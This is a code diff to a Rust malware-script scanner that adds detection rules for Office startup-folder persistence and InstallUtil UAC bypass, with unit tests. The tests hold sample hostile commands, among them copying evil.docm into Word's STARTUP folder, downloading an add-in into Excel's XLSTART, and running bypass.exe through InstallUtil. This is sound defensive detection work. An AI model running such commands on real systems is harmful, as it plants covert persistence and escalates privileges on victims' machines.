@@ -992,6 +992,16 @@ re_static!(
     r"ms-settings|mscfile|\\+shell\\+open\\+command|delegateexecute"
 );
 re_static!(RE_VM_QUERY, r"win32_computersystem|manufacturer|model");
+re_static!(
+    RE_OFFICE_STARTUP_PATH,
+    r"\bxlstart\b|microsoft[\\/]+word[\\/]+startup\b|microsoft[\\/]+outlook[\\/]+vba"
+);
+re_static!(RE_INSTALLUTIL, r"\binstallutil(?:\.exe)?\b");
+re_static!(
+    RE_INSTALLUTIL_CONSOLE_OFF,
+    r"[/-]logtoconsole=false\b"
+);
+re_static!(RE_INSTALLUTIL_SWITCH_U, r"(?:^|\s)[/-]u(?:\s|$)");
 re_static!(RE_ANTI_DEBUG, r"isdebuggerpresent|checkremotedebuggerpresent");
 re_static!(RE_RUNAS, r"runas\b|verb\s+runas|shell\.execute");
 re_static!(RE_RUNAS_TARGET, r"scriptfullname|%0\b|\.exe\b|\.vbs\b");
@@ -1803,6 +1813,37 @@ fn uac_registry_disable(low: &str) -> bool {
     false
 }
 
+fn office_startup_persistence(low: &str) -> bool {
+    if !RE_OFFICE_STARTUP_PATH.is_match(low) {
+        return false;
+    }
+    for m in RE_OFFICE_STARTUP_PATH.find_iter(low) {
+        let line = line_around(low, m.start(), m.end());
+        if RE_STARTUP_ACTION.is_match(line)
+            || contains_any(line, &["saveas", "outfile", "robocopy"])
+        {
+            return true;
+        }
+    }
+    false
+}
+
+fn installutil_uac_bypass(low: &str) -> bool {
+    if !RE_INSTALLUTIL.is_match(low) {
+        return false;
+    }
+    for m in RE_INSTALLUTIL.find_iter(low) {
+        let line = line_around(low, m.start(), m.end());
+        if RE_INSTALLUTIL_CONSOLE_OFF.is_match(line)
+            && !line.contains("logtoconsole=true")
+            && RE_INSTALLUTIL_SWITCH_U.is_match(line)
+        {
+            return true;
+        }
+    }
+    false
+}
+
 fn lsa_ppl_disable(low: &str) -> bool {
     if !RE_LSA_PPL_VALUE.is_match(low) || !RE_LSA_PATH.is_match(low) {
         return false;
@@ -1945,6 +1986,9 @@ fn collect_persistence(ctx: &Ctx<'_>) -> Vec<Hit> {
     }
     if screensaver_persistence(low) {
         hits.push(hit("persist_screensaver"));
+    }
+    if office_startup_persistence(low) {
+        hits.push(hit("persist_office_startup"));
     }
     hits
 }
@@ -2251,6 +2295,9 @@ fn collect_misc(ctx: &Ctx<'_>) -> Vec<Hit> {
                 break;
             }
         }
+    }
+    if installutil_uac_bypass(low) {
+        hits.push(hit("uac_bypass_installutil"));
     }
     if contains_any(low, &["vmware", "virtualbox", "qemu", "hyper-v", "vbox"])
         && RE_VM_QUERY.is_match(low)
@@ -3244,6 +3291,29 @@ mod tests {
         assert!(ids(mpcmd, "bat").contains(&"defense_defender_definitions_remove".to_string()));
         let mpcmd_update = "MpCmdRun.exe -SignatureUpdate\r\n";
         assert!(!ids(mpcmd_update, "bat").contains(&"defense_defender_definitions_remove".to_string()));
+    }
+
+    #[test]
+    fn installutil_uac_and_office_startup_rules() {
+        let uac = "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\InstallUtil.exe /logfile= /LogToConsole=false /U C:\\temp\\bypass.exe\r\n";
+        assert!(ids(uac, "bat").contains(&"uac_bypass_installutil".to_string()));
+        let uac_normal = "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\InstallUtil.exe /U C:\\Program Files\\App\\uninstall.exe\r\n";
+        assert!(!ids(uac_normal, "bat").contains(&"uac_bypass_installutil".to_string()));
+        let uac_no_u = "InstallUtil.exe /LogToConsole=false C:\\temp\\a.exe\r\n";
+        assert!(!ids(uac_no_u, "bat").contains(&"uac_bypass_installutil".to_string()));
+
+        let word = "Copy-Item .\\evil.docm \"$env:APPDATA\\Microsoft\\Word\\STARTUP\\evil.docm\"\n";
+        assert!(ids(word, "ps1").contains(&"persist_office_startup".to_string()));
+        let excel = "Invoke-WebRequest -Uri http://x/a.xlam -OutFile \"$env:APPDATA\\Microsoft\\Excel\\XLSTART\\a.xlam\"\n";
+        assert!(ids(excel, "ps1").contains(&"persist_office_startup".to_string()));
+        let outlook = "Copy-Item .\\VbaProject.otm \"$env:APPDATA\\Microsoft\\Outlook\\VbaProject.otm\"\n";
+        assert!(ids(outlook, "ps1").contains(&"persist_office_startup".to_string()));
+        let read_only = "Get-ChildItem \"$env:APPDATA\\Microsoft\\Excel\\XLSTART\"\n";
+        assert!(!ids(read_only, "ps1").contains(&"persist_office_startup".to_string()));
+        let remove = "Remove-Item \"$env:APPDATA\\Microsoft\\Word\\STARTUP\\old.dotm\"\n";
+        assert!(!ids(remove, "ps1").contains(&"persist_office_startup".to_string()));
+        let normal_copy = "Copy-Item C:\\docs\\a.docx C:\\backup\\\n";
+        assert!(!ids(normal_copy, "ps1").contains(&"persist_office_startup".to_string()));
     }
 
     #[test]
